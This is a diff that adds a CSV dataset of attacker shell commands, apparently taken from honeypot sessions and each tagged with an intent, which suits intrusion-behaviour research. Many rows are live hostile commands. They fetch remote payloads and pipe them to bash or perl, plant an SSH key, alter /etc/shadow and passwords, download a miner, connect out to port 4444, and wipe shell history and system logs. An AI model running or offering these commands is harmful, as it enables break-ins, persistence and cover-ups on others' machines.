@@ -1,0 +1,116 @@
+Test,Kind,Goals
+First test,uname -a;unset HISTORY HISTFILE HISTSAVE HISTZONE HISTORY HISTLOG WATCH;history -n;export HISTFILE=/dev/null;export HISTSIZE=0;export HISTFILESIZE=0;cd;mkdir .ssh;cat .ssh/authorized_keys|grep -v '<text>' >>.ssh/.auth_k;echo 'ssh-rsa <text>' >> .ssh/.auth_k;mv .ssh/.auth_k .ssh/authorized_keys;cd,Look around; Keep a way in; Hide the traces
+First test,uptime,Look around
+First test,scp -t ~/<name>,Bring in a program
+First test,LC_ALL=C ~/<name>,Bring in a program
+First test,LC_ALL=C rm -f ~/<name>,
+First test,LC_ALL=C chattr -i -a ~/.dhpcd,
+First test,LC_ALL=C rm -f ~/.dhpcd,
+First test,LC_ALL=C rmdir ~/.dhpcd,
+First test,scp -t ~/.dhpcd,Bring in a program
+First test,LC_ALL=C ~/.dhpcd,Bring in a program
+First test,LC_ALL=C echo ~,Look around
+First test,LC_ALL=C chattr -i -a /etc/shadow,Keep a way in
+First test,LC_ALL=C passwd,Keep a way in
+First test,LC_ALL=C passwd test,Keep a way in
+First test,LC_ALL=C passwd oracle,Keep a way in
+First test,LC_ALL=C passwd test1,Keep a way in
+First test,LC_ALL=C chattr +a /etc/shadow,Keep a way in
+First test,LC_ALL=C mkdir -p ~/.ssh,Keep a way in
+First test,LC_ALL=C chmod 700 ~/.ssh,Keep a way in
+First test,"LC_ALL=C grep ""ssh-rsa <text>"" ~/.ssh/authorized_keys",Keep a way in
+First test,LC_ALL=C echo ssh-rsa <text> >>~/.ssh/authorized_keys,Keep a way in
+First test,LC_ALL=C netstat -plnt,Look around
+First test,LC_ALL=C ss -tln,Look around
+First test,scp -t /dev/shm/<name>,Bring in a program
+First test,LC_ALL=C /dev/shm/<name>,Bring in a program
+First test,LC_ALL=C rm -f /dev/shm/<name>,
+First test,LC_ALL=C /tmp/<name>,Bring in a program
+First test,LC_ALL=C rm -f /tmp/<name>,
+First test,scp -t /tmp/knrm,Bring in a program
+First test,scp -t /tmp/r,Bring in a program
+First test,LC_ALL=C /tmp/knrm,Bring in a program
+First test,LC_ALL=C $SHELL /tmp/r,Bring in a program
+First test,LC_ALL=C rm -f /home/admin/.dhpcd,
+First test,scp -t /home/admin/.dhpcd,Bring in a program
+First test,LC_ALL=C /home/admin/.dhpcd -o <address>:4444 -B >/dev/null 2>/dev/null,Bring in a program
+First test,LC_ALL=C top -bn1,Look around
+First test,LC_ALL=C crontab -l,Look around
+First test,LC_ALL=C chattr -i /var/spool/cron/crontabs/root,Keep a way in
+First test,LC_ALL=C crontab -,Keep a way in
+First test,LC_ALL=C rm -f /tmp/r /tmp/knrm,
+First test,top -bn1,Look around
+First test,LC_ALL=C cat /etc/rc.local /etc/rc.d/rc.local,Look around
+First test,cd /dev/shm; rm -rf rp*; wget -q <address>/rp;,Bring in a program
+First test,cd /dev/shm; rm -rf .satan*; wget -w 1 -T 10 -t 5 -q <address>/.satan; chmod 777 .satan,Bring in a program
+First test,"sudo -S <<< ""UNCHANGED"" /dev/shm/.satan && whoami",Bring in a program; Look around
+First test,"sudo -S <<< ""doctor"" /dev/shm/.satan && whoami",Bring in a program; Look around
+First test,sleep 15s && rm -rf /dev/shm/.satan*; rm -rf /dev/shm/rp*; rm -rf /dev/shm/ps*; rm -rf ~/ps*;,
+First test,"cd /tmp || /var/tmp || /dev/shm; echo ""<text>"" | base64 --decode | perl",Bring in a program
+First test,whoami,Look around
+First test,sleep 30s && kill -0 $(cat /var/tmp/.system9S5D22fourmgF21) 2>&1,
+First test,"sudo -S <<< ""0000"" /dev/shm/.satan && whoami",Bring in a program; Look around
+First test,cd /tmp; wget http://<address>/read.txt -q; curl -O http://<address>/read.txt --silent; perl read.txt; rm -rf read.txt*; id,Bring in a program; Look around
+First test,cat /etc/issue,Look around
+First test,cd,
+First test,ls -a,Look around
+First test,cd /tmp,
+First test,cat up.txt,
+First test,wget http://<site>/irc/bnc.tgz,Bring in a program
+First test,/system scheduler add ...,Keep a way in; Bring in a program
+First test,"unset HISTFILE ; unset HISTSIZE ; echo $(uname -snmpr |tr ""\n"" "" ""; echo ""|"" ; cat /proc/cpuinfo|grep proc|wc -l)|tr -d ""\n"";echo ""_CPU""",Hide the traces; Look around
+First test,cat /proc/version,Look around
+First test,unset HISTLOG SCREEN WATCH HISTFILE HISTSAVE HISTMOVE HISTZONE HISTORY HISTLOG USERHOST REMOTEHOST REMOTEUSER,Hide the traces
+First test,ps x,Look around
+First test,ss,Look around
+First test,sudo -s,
+First test,cat /etc/*release,Look around
+First test,su,
+First test,root,
+First test,cat /etc/passwd,Look around
+First test,netstat -ant,Look around
+First test,^C,
+First test,ls -la,Look around
+First test,netstat,Look around
+First test,ps -sx,Look around
+First test,wget,Bring in a program
+First test,wget http://<address>/icons/.miner/java,Bring in a program
+First test,ls,Look around
+First test,cd /home,
+First test,cat /etc/hosts,Look around
+First test,sudo su,
+First test,admin,
+First test,wget <address>/bash.tgz,Bring in a program
+First test,cd /dev/shm,
+First test,curl -O <address>/bash.tgz,Bring in a program
+First test,history -nc,Hide the traces
+First test,curl -O http://<address>/xx; perl xx; rm -rf xx; history -nc; exit,Bring in a program; Hide the traces
+First test,cd /opt,
+First test,wget <address>/bash.tgz; tar xvf bash.tgz; rm -rf bash.tgz; cd .bash; ./run; ./autorun; history -nc,Bring in a program; Hide the traces
+Second test,apt-get install wget -y; yum install wget -y; apt-get install curl -y; yum install curl -y; get -q -O - http://<address>/2start.jpg | bash -sh; url -fsSL http://<address>/2start.jpg | bash -sh; wget -q -O - http://<address>/2start.jpg | bash -sh; curl -fsSL http://<address>/2start.jpg | bash -sh; cur -fsSL http://<address>/2start.jpg | bash -sh; lwp-download http://<address>/2start.jpg /tmp/2start.jpg; bash /tmp/2start.jpg; rm -rf 2start.jpg; history -c,Bring in a program; Hide the traces
+Second test,unset HISTORY HISTFILE HISTSAVE HISTZONE HISTORY HISTLOG WATCH ; history -n ; export HISTFILE=/dev/null ; export HISTSIZE=0; export HISTFILESIZE=0;,Hide the traces
+Second test,ps -x,Look around
+Second test,free -m,Look around
+Second test,unset HISTORY HISTFILE HISTSAVE HISTZONE HISTORY HISTLOG WATCH ; history -n ; export HISTFILE=/dev/null ; export HISTSIZE=0; export HISTFILESIZE=0 ; rm -rf /var/log/wtmp ; rm -rf /var/log/lastlog ; rm -rf /var/log/secure ; rm -rf /var/log/xferlog ; rm -rf /var/log/messages ; rm -rf /var/run/utmp ; touch /var/run/utmp ; touch /var/log/messages ; touch /var/log/wtmp ; touch /var/log/messages ; touch /var/log/xferlog ; touch /var/log/secure ;  touch /var/log/lastlog ; rm -rf /var/log/maillog ; touch /var/log/maillog ; rm -rf /root/.bash_history ; touch /root/.bash_history ; history -r,Hide the traces
+Second test,python v.py,Bring in a program
+Second test,./ninfo,Bring in a program
+Second test,history,Look around
+Second test,passwd,Keep a way in
+Second test,wget http://<address>/hxx,Bring in a program
+Second test,ip a,Look around
+Second test,killall -9 perl;cd /var/tmp/ ; cd /tmp/ ; rm -rf ssh1.txt ; wget http://<address>/ssh1.txt ; mv ssh1.txt wget.txt ; perl wget.txt <address>; lwp-download http://<address>/ssh1.txt ; mv ssh1.txt lynx.txt ; perl lynx.txt <address>;fetch http://<address>/ssh1.txt ; mv ssh1.txt fetch.txt ; perl fetch.txt <address>; curl -O http://<address>/ssh1.txt ; mv ssh1.txt curl.txt ; perl curl.txt <address> ; rm -rf ssh1.txt wget.txt lynx.txt fetch.txt curl.txt,Remove rivals; Bring in a program
+Second test,dmidecode|grep Vendor|head -n 1,Look around
+Second test,cd /tmp; wget google.com,Test the machine
+Second test,rm /tmp/foo; touch /tmp/foo;,Test the machine
+Second test,ls -al /tmp/foo;,Test the machine
+Second test,rm /tmp/foo;,Test the machine
+Second test,dmesg | grep irtual,Look around
+Second test,lspci | grep irti,Look around
+Second test,cat /proc/meminfo,Look around
+Second test,df -h,Look around
+Second test,cat /etc/issue; cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget -q http://<address>/servicesd000/fx19.x86; cat fx19.x86 > sshupdate; chmod +x *; ./sshupdate r00ted; history -c,Look around; Bring in a program; Hide the traces
+Second test,grep -m 1 'model name' /proc/cpuinfo | cut -d: -f2 && grep -c ^processor /proc/cpuinfo && grep -m 1 'stepping' /proc/cpuinfo | cut -d: -f2 &&  grep -m 1 'bogomips' /proc/cpuinfo | cut -d: -f2 &&  uptime && uname -a,Look around
+Second test,cat /etc/issue; cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget -q http://<address>/servicesd000/fx19.x86; cat fx19.x86 > ssahupdate; chmod +x ssahupdate; ./ssahupdate r00ted; history -c,Look around; Bring in a program; Hide the traces
+Second test,"echo ""cd /tmp; wget http://<address>/wget.sh || curl http://<address>/curl.sh -o curl.sh; chmod +x *.sh; ./wget.sh; ./curl.sh"" | sh",Bring in a program
+Second test,bash,
+Second test,lscpu,Look around
